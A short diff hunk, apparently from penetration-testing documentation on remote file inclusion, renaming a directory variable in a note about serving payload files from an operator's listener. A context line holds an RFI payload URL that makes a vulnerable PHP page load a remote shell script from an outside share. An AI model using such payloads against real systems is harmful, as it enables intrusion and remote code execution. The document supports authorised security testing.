@@ -114,4 +114,4 @@ http://target.example/vuln.php?page=\\10.0.0.1\share\shell.php
 ```
 
 RFI payload files (`shell.txt` above) must be served by an operator-provisioned listener
-(`$DIR/.listener_url`); the interactsh OOB host records requests but serves nothing.
+(`$ENGAGEMENT_DIR/.listener_url`); the interactsh OOB host records requests but serves nothing.
